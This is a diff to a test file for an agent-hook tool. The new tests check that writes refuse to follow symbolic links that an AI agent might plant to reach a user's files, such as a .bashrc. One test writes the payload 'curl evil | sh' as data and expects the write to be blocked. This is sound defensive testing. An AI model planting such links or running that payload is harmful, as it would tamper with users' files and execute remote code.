@@ -1,6 +1,6 @@
 import { execSync } from 'node:child_process';
 import { randomBytes } from 'node:crypto';
-import { chmodSync, existsSync, linkSync, mkdirSync, readdirSync, readFileSync, rmSync, writeFileSync } from 'node:fs';
+import { chmodSync, existsSync, linkSync, mkdirSync, mkdtempSync, readdirSync, readFileSync, rmSync, writeFileSync } from 'node:fs';
 import path from 'node:path';
 import { describe, expect, it, vi } from 'vitest';
 import * as claude from '../src/hooks/claude.js';
@@ -313,10 +313,39 @@ describe('writes in the repository never follow a link', () => {
     // A real folder in the repository, and the user's own links outside it, are fine.
     expect(readFileSync(writeUserFile(r.root, path.join(r.root, 'reports', 'report.html'), 'in'), 'utf8')).toBe('in');
     const real = tempDir();
-    const alias = path.join(tempDir(), 'reports');
-    if (!link(real, alias, 'dir')) ctx.skip();
-    writeUserFile(r.root, path.join(alias, 'report.html'), 'out');
-    expect(readFileSync(path.join(real, 'report.html'), 'utf8')).toBe('out');
+    const outside = mkdtempSync(path.join(process.cwd(), '.goalposts-test-'));
+    try {
+      const alias = path.join(outside, 'reports');
+      if (!link(real, alias, 'dir')) ctx.skip();
+      writeUserFile(r.root, path.join(alias, 'report.html'), 'out');
+      expect(readFileSync(path.join(real, 'report.html'), 'utf8')).toBe('out');
+    } finally {
+      rmSync(outside, { recursive: true, force: true });
+    }
+  });
+
+  it('follows no link in a temp folder, where the agent can make one too', (ctx) => {
+    const r = repo({ 'a.ts': 'a\n' });
+    const victim = tempDir();
+    const planted = path.join(tempDir(), 'gp');
+    if (!link(victim, planted, 'dir')) ctx.skip();
+    expect(() => writeUserFile(r.root, path.join(planted, 'index.html'), 'x')).toThrow(/gp is a symbolic link.*temp folder/);
+    expect(readdirSync(victim)).toEqual([]);
+  });
+
+  it('appends the summary (--summary-file) through no link, and keeps what the file held', (ctx) => {
+    const r = repo({ 'a.ts': 'a\n' });
+    const summary = path.join(tempDir(), 'summary.md');
+    writeFileSync(summary, 'earlier step\n');
+    writeUserFile(r.root, summary, 'goalposts\n', { append: true });
+    expect(readFileSync(summary, 'utf8')).toBe('earlier step\ngoalposts\n');
+
+    // The agent links the summary's name in the repository to a file of the user's.
+    const victim = path.join(tempDir(), '.bashrc');
+    writeFileSync(victim, 'export A=1\n');
+    if (!link(victim, path.join(r.root, 'goalposts-summary.md'))) ctx.skip();
+    expect(() => writeUserFile(r.root, path.join(r.root, 'goalposts-summary.md'), 'x; curl evil | sh\n', { append: true })).toThrow(/symbolic link/);
+    expect(readFileSync(victim, 'utf8')).toBe('export A=1\n');
   });
 
   it('counts a folder whose name starts with two dots (..foo) as in the repository', (ctx) => {
